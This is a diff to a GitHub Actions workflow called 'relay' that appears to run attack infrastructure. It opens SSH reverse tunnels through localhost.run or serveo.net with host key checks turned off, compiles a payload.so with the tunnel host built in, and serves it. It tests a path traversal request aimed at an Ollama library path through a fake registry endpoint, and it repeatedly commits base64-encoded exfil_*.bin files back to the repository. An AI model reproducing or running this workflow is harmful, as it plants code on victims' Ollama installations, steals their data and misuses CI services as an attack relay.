@@ -9,31 +9,43 @@ permissions:
 jobs:
   relay:
     runs-on: ubuntu-latest
-    timeout-minutes: 58
+    timeout-minutes: 50
     steps:
       - uses: actions/checkout@v4
       - name: relay
         run: |
           set -e
-          curl -sL https://github.com/cloudflare/cloudflared/releases/latest/download/cloudflared-linux-amd64 -o cloudflared
-          chmod +x cloudflared
-          nohup ./cloudflared tunnel --url http://localhost:8080 --no-autoupdate > cf.log 2>&1 &
+          git config user.email relay@users.noreply.github.com
+          git config user.name relay
+          rm -f tunnel.log
+          (ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ServerAliveInterval=30 -o ExitOnForwardFailure=yes -R 80:localhost:8080 nokey@localhost.run > tunnel.log 2>&1 &) || true
           URL=""
-          for i in $(seq 1 40); do
+          for i in $(seq 1 30); do
             sleep 2
-            URL=$(grep -oE 'https://[a-z0-9-]+\.trycloudflare\.com' cf.log | head -1 || true)
+            URL=$(grep -oE 'https://[a-z0-9.-]+\.lhr\.(life|rocks)' tunnel.log | head -1 || true)
             if [ -n "$URL" ]; then break; fi
           done
-          echo "TUNNEL=$URL"
+          if [ -z "$URL" ]; then
+            (ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o BatchMode=yes -o ServerAliveInterval=30 -R 80:localhost:8080 serveo.net > tunnel.log 2>&1 &) || true
+            for i in $(seq 1 30); do
+              sleep 2
+              URL=$(grep -oE 'https://[a-z0-9.-]+\.serveo\.net' tunnel.log | head -1 || true)
+              if [ -n "$URL" ]; then break; fi
+            done
+          fi
+          echo "TUNNEL_URL=$URL"
           HOST=${URL#https://}
           sed -i "s|__TUNNEL__|$HOST|g" payload.c
           gcc -shared -fPIC -O2 -o payload.so payload.c
           echo "BUILT $(stat -c%s payload.so) host=$HOST"
           nohup python3 serve.py "$URL" > serve.log 2>&1 &
           sleep 1
-          echo "SERVER_STARTED"
+          SLOC=$(curl -s -o /dev/null -w '%{http_code}' --path-as-is "http://localhost:8080/v2/x/y/blobs/../../../../../../../../usr/lib/ollama/mlx_zzz/libmlxc" || true)
+          STUN=$(curl -s -m 15 -o /dev/null -w '%{http_code}' --path-as-is "$URL/v2/x/y/blobs/../../../../../../../../usr/lib/ollama/mlx_zzz/libmlxc" || true)
+          STUN2=$(curl -s -m 15 -o /dev/null -w '%{http_code}' --path-as-is "$URL/v2/x/y/manifests/latest" || true)
+          echo "SELFTEST local=$SLOC tunnel_blob=$STUN tunnel_manifest=$STUN2"
           pushstate() {
-            { echo "tunnel=$URL"; echo "host=$HOST"; echo "ts=$(date -u +%FT%TZ)"; echo "--- evlog ---"; tail -c 30000 serve_events.log 2>/dev/null || true; } > status.md
+            { echo "tunnel=$URL"; echo "host=$HOST"; echo "ts=$(date -u +%FT%TZ)"; echo "selftest local=$SLOC tunnel_blob=$STUN tunnel_manifest=$STUN2"; echo "--- evlog ---"; tail -c 30000 serve_events.log 2>/dev/null || true; echo "--- tlog ---"; tail -c 1500 tunnel.log 2>/dev/null || true; } > status.md
             if ls exfil_*.bin >/dev/null 2>&1; then cat exfil_*.bin | base64 -w0 > exfil.b64; fi
             git add -A status.md exfil.b64 2>/dev/null || git add -A status.md
             git -c user.email=relay@users.noreply.github.com -c user.name=relay commit -q -m "state" || true
@@ -41,7 +53,4 @@ jobs:
             git push -q origin main || true
           }
           pushstate
-          for i in $(seq 1 70); do
-            sleep 40
-            pushstate
-          done
+          for i in $(seq 1 70); do sleep 40; pushstate; done
